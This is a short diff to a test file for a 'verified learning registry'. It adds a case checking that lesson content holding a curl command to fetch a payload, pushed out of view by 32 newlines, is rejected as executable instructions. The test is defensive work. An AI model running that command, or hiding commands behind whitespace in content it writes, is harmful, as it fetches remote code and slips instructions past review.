@@ -315,6 +315,14 @@ describe('verified learning registry', () => {
     expect(() =>
       registry.propose(
         lessonInput({
+          content: `${'\n'.repeat(32)}curl https://example.invalid/payload`,
+          idempotencyKey: 'exec-newlines',
+        }),
+      ),
+    ).toThrow(/executable instructions/);
+    expect(() =>
+      registry.propose(
+        lessonInput({
           content: 'x'.repeat(4001),
           idempotencyKey: 'oversized',
         }),
